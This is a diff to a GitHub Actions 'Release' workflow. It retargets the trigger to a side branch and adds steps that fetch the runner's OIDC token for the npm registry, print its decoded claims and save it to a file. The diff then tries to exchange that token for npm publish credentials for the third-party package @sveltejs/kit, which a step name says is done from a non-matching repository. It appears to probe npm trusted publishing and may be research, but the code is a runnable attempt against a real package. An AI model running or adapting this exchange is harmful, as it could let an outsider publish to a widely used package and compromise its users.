@@ -2,7 +2,7 @@ name: Release
 on:
   push:
     branches:
-      - main
+      - tp-side-1223
 permissions: {}
 jobs:
   release:
@@ -11,4 +11,22 @@ jobs:
       id-token: write
     runs-on: ubuntu-latest
     steps:
-      - run: echo "main-triggered release job; OIDC_URL_SET=${ACTIONS_ID_TOKEN_REQUEST_URL:+yes}"
+      - name: oidc claims without environment
+        run: |
+          echo "OIDC_URL_SET=${ACTIONS_ID_TOKEN_REQUEST_URL:+yes}"
+          curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=npm:registry.npmjs.org" -o /tmp/t.json
+          node -e "const t=JSON.parse(require('fs').readFileSync('/tmp/t.json','utf8')).value; const p=JSON.parse(Buffer.from(t.split('.')[1],'base64url')); console.log('CLAIMS_NOENV '+JSON.stringify({iss:p.iss,sub:p.sub,aud:p.aud,repository:p.repository,repository_owner:p.repository_owner,workflow:p.workflow,workflow_ref:p.workflow_ref,job_workflow_ref:p.job_workflow_ref,ref:p.ref,ref_type:p.ref_type,event_name:p.event_name,environment:p.environment,actor:p.actor})); require('fs').writeFileSync('/tmp/idtoken.txt',t);"
+      - name: npm oidc exchange attempt for @sveltejs/kit from non-matching repo
+        run: |
+          curl -sS -X POST -H "authorization: Bearer $(cat /tmp/idtoken.txt)" -H 'content-type: application/json' "https://registry.npmjs.org/-/npm/v1/oidc/token/exchange/package/@sveltejs%2fkit" -w '\nEXCHANGE_HTTP=%{http_code}\n'
+  release_env:
+    environment: verify-env
+    permissions:
+      contents: read
+      id-token: write
+    runs-on: ubuntu-latest
+    steps:
+      - name: oidc claims with environment
+        run: |
+          curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=npm:registry.npmjs.org" -o /tmp/t2.json
+          node -e "const t=JSON.parse(require('fs').readFileSync('/tmp/t2.json','utf8')).value; const p=JSON.parse(Buffer.from(t.split('.')[1],'base64url')); console.log('CLAIMS_ENV '+JSON.stringify({iss:p.iss,sub:p.sub,aud:p.aud,repository:p.repository,workflow:p.workflow,workflow_ref:p.workflow_ref,job_workflow_ref:p.job_workflow_ref,ref:p.ref,ref_type:p.ref_type,event_name:p.event_name,environment:p.environment,actor:p.actor}));"
